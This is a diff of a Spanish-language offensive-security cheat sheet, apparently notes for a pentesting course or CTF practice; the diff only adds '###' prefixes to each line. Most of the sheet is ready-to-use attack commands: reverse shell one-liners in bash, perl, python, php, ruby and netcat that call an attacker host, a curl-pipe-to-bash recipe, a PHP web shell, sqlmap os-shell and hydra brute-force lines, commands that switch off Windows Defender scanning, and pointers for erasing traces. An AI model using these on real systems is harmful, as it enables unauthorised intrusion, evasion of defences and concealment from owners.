@@ -1,305 +1,305 @@
-TRANSFERENCIA DE ARCHIVOS  
-.........................
+### TRANSFERENCIA DE ARCHIVOS  
+### .........................
 
-sudo python -m http.server 80
-sudo python -m SimpleHTTPServer 80
-    Para conectarse: via web o si la maquina es windows: powershell -c "Invoke-WebRequest -Uri 'http://[IP]:[PUERTO]/recurso' -OutFile 'C:\Windows\Temp\nombrequequeramos'"
-    O tambien... Invoke-WebRequest http://[IP]/[RECURSO] -OutFile [NOMBREQUEQUERAMOS]
-sudo python smbserver.py [como se llamara el recurso a compartir] [nombre del recurso a compartir] ej smbserver.py compartida /home/user
-    Para conectarse: copy \\IP\recurso
+### sudo python -m http.server 80
+### sudo python -m SimpleHTTPServer 80
+###     Para conectarse: via web o si la maquina es windows: powershell -c "Invoke-WebRequest -Uri 'http://[IP]:[PUERTO]/recurso' -OutFile 'C:\Windows\Temp\nombrequequeramos'"
+###     O tambien... Invoke-WebRequest http://[IP]/[RECURSO] -OutFile [NOMBREQUEQUERAMOS]
+### sudo python smbserver.py [como se llamara el recurso a compartir] [nombre del recurso a compartir] ej smbserver.py compartida /home/user
+###     Para conectarse: copy \\IP\recurso
 
-mas en.... FileTransfer-Win-Lin-Guide.pdf
+### mas en.... FileTransfer-Win-Lin-Guide.pdf
 
 
-TRATAMIENTO TTY
-...............
-script /dev/null -c bash
-ctrl+z
-stty raw-echo
-fg
-reset
-xterm
-export TERM=xterm
-export SHELL=bash
-stty rows 52 columns 187
+### TRATAMIENTO TTY
+### ...............
+### script /dev/null -c bash
+### ctrl+z
+### stty raw-echo
+### fg
+### reset
+### xterm
+### export TERM=xterm
+### export SHELL=bash
+### stty rows 52 columns 187
 
-mas en.... tratamiento_tty.pdf
+### mas en.... tratamiento_tty.pdf
 
 
-FUZZING WEB
-...........
+### FUZZING WEB
+### ...........
 
-wfuzz -c -t 400 --hc=404 -w [wordlist] [url]/FUZZ
-wfuzz -c -t 400 --hc=404 -w [wordlist] -w [archivo_extensiones] [url]/FUZZ.FUZ2Z
-wfuzz -c -t 400 --hc=404 -z range,0-100 http://IP/note.php?note=FUZZ --> probar numeros del 0 al 100
+### wfuzz -c -t 400 --hc=404 -w [wordlist] [url]/FUZZ
+### wfuzz -c -t 400 --hc=404 -w [wordlist] -w [archivo_extensiones] [url]/FUZZ.FUZ2Z
+### wfuzz -c -t 400 --hc=404 -z range,0-100 http://IP/note.php?note=FUZZ --> probar numeros del 0 al 100
 
-nmap --script http-enum -p [PUERTO] [IP]
+### nmap --script http-enum -p [PUERTO] [IP]
 
-gobuster dir --url http://IP --wordlist /usr/share/wordlists/dirb/big.txt
+### gobuster dir --url http://IP --wordlist /usr/share/wordlists/dirb/big.txt
 
-dirsearch -u http://[IP]/ -w /usr/share/dirbuster/wordlists/directory-list-2.3-medium.txt -t 150 -e php,txt,html -f
+### dirsearch -u http://[IP]/ -w /usr/share/dirbuster/wordlists/directory-list-2.3-medium.txt -t 150 -e php,txt,html -f
 
-Si para acceder al sitio web salta un cuadro emergente pidiendo credenciales y las conocemos, para fuzzear esa parte a la que accedemos despues del login:
-    dirb http://[IP]/ -u user:password
+### Si para acceder al sitio web salta un cuadro emergente pidiendo credenciales y las conocemos, para fuzzear esa parte a la que accedemos despues del login:
+###     dirb http://[IP]/ -u user:password
 
 
-REVERSE SHELL
-.............
+### REVERSE SHELL
+### .............
 
-https://ironhackers.es/herramientas/reverse-shell-cheat-sheet/
-https://deephacking.tech/reverse-shells-en-windows/
+### https://ironhackers.es/herramientas/reverse-shell-cheat-sheet/
+### https://deephacking.tech/reverse-shells-en-windows/
 
-si no funciona....
-    1.creamos un script .sh con bash -i >& /dev/tcp/IP/PUERTO 0>&1
-    2.compartimos ese archivo mediante python -m....
-    3.lo ejecutamos /usr/bin/curl IP/ARCHIVO|bash
+### si no funciona....
+###     1.creamos un script .sh con bash -i >& /dev/tcp/IP/PUERTO 0>&1
+###     2.compartimos ese archivo mediante python -m....
+###     3.lo ejecutamos /usr/bin/curl IP/ARCHIVO|bash
 
-mas en... ShellsInversasCheatSheet.txt
+### mas en... ShellsInversasCheatSheet.txt
 
-Los siguientes ejemplos suponen que la IP del atacante es 8.8.8.8 y utiliza el puerto 8080 para la conexión.
-Por lo tanto, en todos estos casos, debe escuchar el puerto 8080 con el siguiente comando:
-nc -vv -l -p 8080
-Más info en los videos 26 y 27 del curso.
+### Los siguientes ejemplos suponen que la IP del atacante es 8.8.8.8 y utiliza el puerto 8080 para la conexión.
+### Por lo tanto, en todos estos casos, debe escuchar el puerto 8080 con el siguiente comando:
+### nc -vv -l -p 8080
+### Más info en los videos 26 y 27 del curso.
 
 
-// Bash
-bash -i >& /dev/tcp/8.8.8.8/8080 0>&1
+### // Bash
+### bash -i >& /dev/tcp/8.8.8.8/8080 0>&1
 
-// Perl
-perl -e 'use Socket;$i="8.8.8.8";$p=8080;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/sh -i");};'
+### // Perl
+### perl -e 'use Socket;$i="8.8.8.8";$p=8080;socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/sh -i");};'
 
-// Python
-python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("8.8.8.8",8080));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call(["/bin/sh","-i"]);'
+### // Python
+### python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("8.8.8.8",8080));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call(["/bin/sh","-i"]);'
 
-// PHP
-php -r '$sock=fsockopen("8.8.8.8",8080);exec("/bin/sh -i <&3 >&3 2>&3");'
+### // PHP
+### php -r '$sock=fsockopen("8.8.8.8",8080);exec("/bin/sh -i <&3 >&3 2>&3");'
 
-// Ruby
-ruby -rsocket -e'f=TCPSocket.open("8.8.8.8",8080).to_i;exec sprintf("/bin/sh -i <&%d >&%d 2>&%d",f,f,f)'
+### // Ruby
+### ruby -rsocket -e'f=TCPSocket.open("8.8.8.8",8080).to_i;exec sprintf("/bin/sh -i <&%d >&%d 2>&%d",f,f,f)'
 
-// Netcat
-nc -e /bin/sh 8.8.8.8 8080
+### // Netcat
+### nc -e /bin/sh 8.8.8.8 8080
 
 
-WEB SHELL
-.........
+### WEB SHELL
+### .........
 
-<?php
-    echo "<pre>" . shell_exec($_REQUEST['cmd']) . "</pre>";   
-?>
+### <?php
+###     echo "<pre>" . shell_exec($_REQUEST['cmd']) . "</pre>";   
+### ?>
 
-Para llamar a la webshell --> http://[IP]/webshell.php?cmd=ls
+### Para llamar a la webshell --> http://[IP]/webshell.php?cmd=ls
 
-https://github.com/pentestmonkey/php-reverse-shell/blob/master/php-reverse-shell.php
-https://book.hacktricks.xyz/shells/shells/msfvenom
-https://github.com/frizb/MSF-Venom-Cheatsheet
-    
+### https://github.com/pentestmonkey/php-reverse-shell/blob/master/php-reverse-shell.php
+### https://book.hacktricks.xyz/shells/shells/msfvenom
+### https://github.com/frizb/MSF-Venom-Cheatsheet
+###     
 
 
-COMMON PORTS
-............
+### COMMON PORTS
+### ............
 
-25 - SMTP
-22 - SSH
-110 - POP3
-143 - IMAP
-80 - HTTP
-443 - HTTPS
-137, 138, 139 - NETBIOS
-115 - SFTP
-23 - Telnet
-21 - FTP
-3389 - RDP
-3306 - MySQL
-1433 - MS SQL Server
-445 - SMB
+### 25 - SMTP
+### 22 - SSH
+### 110 - POP3
+### 143 - IMAP
+### 80 - HTTP
+### 443 - HTTPS
+### 137, 138, 139 - NETBIOS
+### 115 - SFTP
+### 23 - Telnet
+### 21 - FTP
+### 3389 - RDP
+### 3306 - MySQL
+### 1433 - MS SQL Server
+### 445 - SMB
 
 
-HOW TO SET ROUTE
-.................
+### HOW TO SET ROUTE
+### .................
 
-ip route add <Network To Which We Need Access> via <GATEWAY>
-    ejemplo:
-        ip route add 192.168.1.0/24 via 10.10.15.1
+### ip route add <Network To Which We Need Access> via <GATEWAY>
+###     ejemplo:
+###         ip route add 192.168.1.0/24 via 10.10.15.1
 
 
-BANNER GRABING
-...............
+### BANNER GRABING
+### ...............
 
-nc -nv  <IP> <port>
+### nc -nv  <IP> <port>
 
 
-SQLMAP
-.......
+### SQLMAP
+### .......
 
-sqlmap -u http://<IP address> -p parameter
+### sqlmap -u http://<IP address> -p parameter
 
-sqlmap -u http://<IP address> –os-shell
+### sqlmap -u http://<IP address> –os-shell
 
-sqlmap -u http://<IP address> –dump
+### sqlmap -u http://<IP address> –dump
 
-https://hackersonlineclub.com/sql-injection-cheatsheet/
+### https://hackersonlineclub.com/sql-injection-cheatsheet/
 
 
-CRACKING PASSWORDS
-...................
+### CRACKING PASSWORDS
+### ...................
 
-john -wordlist /path/to/wordlist -users=users.txt hashfile
+### john -wordlist /path/to/wordlist -users=users.txt hashfile
 
-mas en.... Practical_Password_Cracking.pdf
+### mas en.... Practical_Password_Cracking.pdf
 
 
-HYDRA
-......
+### HYDRA
+### ......
 
-hydra -L users.txt -P pass.txt -t 10 <IP address> ssh -s 22
-hydra -L user.txt -P /usr/share/wordlists/rockyou.txt [IP] http-post-form "[URL]:[TOKEN-URL]:Login failed"
+### hydra -L users.txt -P pass.txt -t 10 <IP address> ssh -s 22
+### hydra -L user.txt -P /usr/share/wordlists/rockyou.txt [IP] http-post-form "[URL]:[TOKEN-URL]:Login failed"
 
-Replace "ssh" with any service name
+### Replace "ssh" with any service name
 
 
-SMB
-....
+### SMB
+### ....
 
-enum4linux -a <IP address>
-smbclient -L IP -N
+### enum4linux -a <IP address>
+### smbclient -L IP -N
 
-    Para conectarse:
-        smbclient //IP/RECURSO -n
-    Una vez dentro para descargar archivos:
-        prompt off
-        mget *
-        smbget -R smb://IP/recurso
+###     Para conectarse:
+###         smbclient //IP/RECURSO -n
+###     Una vez dentro para descargar archivos:
+###         prompt off
+###         mget *
+###         smbget -R smb://IP/recurso
 
-nmap -p 445 --script=smb-enum-shares.nse,smb-enum-users.nse [IP]
+### nmap -p 445 --script=smb-enum-shares.nse,smb-enum-users.nse [IP]
 
-mas en.... SMB_Enum&Exploitation.pdf
+### mas en.... SMB_Enum&Exploitation.pdf
 
 
-NFS
-....
+### NFS
+### ....
 
-*Listar recursos nfs en una maquina:
-    showmount -e [IP]
+### *Listar recursos nfs en una maquina:
+###     showmount -e [IP]
 
-*Para conectarse al recurso:
-    sudo mount -t nfs IP:/recurso unacarpetanuestra
+### *Para conectarse al recurso:
+###     sudo mount -t nfs IP:/recurso unacarpetanuestra
 
 
-BORRAR RASTRO RAPIDAMENTE EN MAQUINAS LINUX
-............................................
+### BORRAR RASTRO RAPIDAMENTE EN MAQUINAS LINUX
+### ............................................
 
-shred -zun 5 -v
+### shred -zun 5 -v
 
-https://hackingpassion.com/clear-your-tracks-on-linux/
-https://null-byte.wonderhowto.com/how-to/clear-logs-bash-history-hacked-linux-systems-cover-your-tracks-remain-undetected-0244768/
+### https://hackingpassion.com/clear-your-tracks-on-linux/
+### https://null-byte.wonderhowto.com/how-to/clear-logs-bash-history-hacked-linux-systems-cover-your-tracks-remain-undetected-0244768/
 
 
-ESCAPAR COMANDOS
-.................
+### ESCAPAR COMANDOS
+### .................
 
-Simplemente hay que poner ciertos carácteres aleatorios ocupando el espacio que habria al poner el comando normal con su ruta completa, por ejemplo:
+### Simplemente hay que poner ciertos carácteres aleatorios ocupando el espacio que habria al poner el comando normal con su ruta completa, por ejemplo:
 
-cat
-    normal= cat /etc/passwd 
-    extendido= /bin/cat /etc/passwd
-    extendido escapado= /???/??t /etc/passwd
-    extendido normal=c${HOA}at /etc/passwd
+### cat
+###     normal= cat /etc/passwd 
+###     extendido= /bin/cat /etc/passwd
+###     extendido escapado= /???/??t /etc/passwd
+###     extendido normal=c${HOA}at /etc/passwd
 
 
 
-METASPLOIT INIT
-................
+### METASPLOIT INIT
+### ................
 
-sudo msfdb init
-sudo service postgresql start
-sudo msfconsole
+### sudo msfdb init
+### sudo service postgresql start
+### sudo msfconsole
 
 
 
-METERPRETER A SESION ESTABLE DE METERPRETER
-...........................................
+### METERPRETER A SESION ESTABLE DE METERPRETER
+### ...........................................
 
-Ver el pdf meterpreter-to-stable.meterpreter.pdf
+### Ver el pdf meterpreter-to-stable.meterpreter.pdf
 
 
-TRATAMIENTO DE IMAGENES
-........................
+### TRATAMIENTO DE IMAGENES
+### ........................
 
-exiftool imagen.png --> Sacar datos exif de una imagen
-strings imagen.png --> Sacar los strings, texto, datos ocultos de una imagen
+### exiftool imagen.png --> Sacar datos exif de una imagen
+### strings imagen.png --> Sacar los strings, texto, datos ocultos de una imagen
 
 
-OTROS RECURSOS
-...............
+### OTROS RECURSOS
+### ...............
 
-Extension firefox Hack-Tools
-Hacking_Help_Sheet_Resume1.png
-Hacking_Help_Sheet_Resume2.png
+### Extension firefox Hack-Tools
+### Hacking_Help_Sheet_Resume1.png
+### Hacking_Help_Sheet_Resume2.png
 
 
-BUSCAR ARCHIVOS SUID,SGID,StickyBit
-....................................
+### BUSCAR ARCHIVOS SUID,SGID,StickyBit
+### ....................................
 
-find / -perm -u=s -type f 2>/dev/nul
-find / -perm -4000 2>/dev/null
+### find / -perm -u=s -type f 2>/dev/nul
+### find / -perm -4000 2>/dev/null
 
 
-WPSCAN
-.......
+### WPSCAN
+### .......
 
-wpscan --url [URL] -e u
-wpscan --url [URL]
-wpscan --url [URL] --usernames admin --passwords rockyou.txt --max-threads 5 --> Fuerza bruta panel login wordpress
-wpscan --url [URL] -e vp --> Enumerar plugins vulnerables en el sitio web
+### wpscan --url [URL] -e u
+### wpscan --url [URL]
+### wpscan --url [URL] --usernames admin --passwords rockyou.txt --max-threads 5 --> Fuerza bruta panel login wordpress
+### wpscan --url [URL] -e vp --> Enumerar plugins vulnerables en el sitio web
 
 
-WINDOWS TRICKS
-...............
+### WINDOWS TRICKS
+### ...............
 
-Información sobre Windows Defender → "sc query windefend"
+### Información sobre Windows Defender → "sc query windefend"
 
-Enumeración de todos los servicios corriendo en la máquina (incluyendo antivirus) → "sc queryex type= service"
+### Enumeración de todos los servicios corriendo en la máquina (incluyendo antivirus) → "sc queryex type= service"
 
-Enumeración de los antivirus que tiene el equipo → "WMIC /Node:localhost /Namespace:\\root\SecurityCenter2 Path AntivirusProduct Get displayName"
+### Enumeración de los antivirus que tiene el equipo → "WMIC /Node:localhost /Namespace:\\root\SecurityCenter2 Path AntivirusProduct Get displayName"
 
-Configuración y estado del firewall (características activadas y desactivadas...) → "netsh advfirewall firewall dump"
+### Configuración y estado del firewall (características activadas y desactivadas...) → "netsh advfirewall firewall dump"
 
-Podemos probar a deshabilitar el escaneo de todos los ficheros descargados y/o adjuntos para subir nuestros ficheros... → "Set-MpPreference -DisableRealtimeMonitoring $true; Get-MpComputerStatus" luego → "Set-MpPreference -DisableIOAVProtection $true"
+### Podemos probar a deshabilitar el escaneo de todos los ficheros descargados y/o adjuntos para subir nuestros ficheros... → "Set-MpPreference -DisableRealtimeMonitoring $true; Get-MpComputerStatus" luego → "Set-MpPreference -DisableIOAVProtection $true"
 
-Listar reglas de AppLocker → "Get-AppLockerPolicy -Effective | select -ExpandProperty RuleCollections"
+### Listar reglas de AppLocker → "Get-AppLockerPolicy -Effective | select -ExpandProperty RuleCollections"
 
 
-LINUX TRICKS /var/www/html
-...........................
+### LINUX TRICKS /var/www/html
+### ...........................
 
-Si tras ganar acceso a una shell en la maquina objetivo, somos un usuario con pocos privilegios pero tenemos acceso a /var/www/html podemos buscar mediante el siguiente comando find archivos de configuracion que contengan contraseñas o datos sensibles, para empezar a ganar privilegios:
-    find . -iname '*config*' -type f -exec grep -nie 'pass.*=' --color=always /dev/null {} \;
+### Si tras ganar acceso a una shell en la maquina objetivo, somos un usuario con pocos privilegios pero tenemos acceso a /var/www/html podemos buscar mediante el siguiente comando find archivos de configuracion que contengan contraseñas o datos sensibles, para empezar a ganar privilegios:
+###     find . -iname '*config*' -type f -exec grep -nie 'pass.*=' --color=always /dev/null {} \;
 
 
-RDP
-....
+### RDP
+### ....
 
-xfreerdp /u:[USER] /p:[PASS] /v:[IP] /cert-ignore -- Para conectarse por RDP a un equipo
+### xfreerdp /u:[USER] /p:[PASS] /v:[IP] /cert-ignore -- Para conectarse por RDP a un equipo
 
 
-VULNERABILIDAD LOG4J
-....................
+### VULNERABILIDAD LOG4J
+### ....................
 
-https://guglia001.github.io/cve/poc/articulo/log4j-CVE-POC/
-https://jmlgomez73.github.io/log4shell/
-https://github.com/fullhunt/log4j-scan
+### https://guglia001.github.io/cve/poc/articulo/log4j-CVE-POC/
+### https://jmlgomez73.github.io/log4shell/
+### https://github.com/fullhunt/log4j-scan
 
-ACTIVE DIRECTORY
-................
+### ACTIVE DIRECTORY
+### ................
 
-https://www.hackplayers.com/2022/03/top10-de-ataques-al-directorio-activo.html
+### https://www.hackplayers.com/2022/03/top10-de-ataques-al-directorio-activo.html
 
 
-DESCARGA DE ARCHIVOS POR COMANDO
-.................................
+### DESCARGA DE ARCHIVOS POR COMANDO
+### .................................
 
-Linux --> wget [URL]
-Windows --> powershell -c "Invoke-WebRequest -Uri '[URL]'" -OutFile archivo
+### Linux --> wget [URL]
+### Windows --> powershell -c "Invoke-WebRequest -Uri '[URL]'" -OutFile archivo
 
 
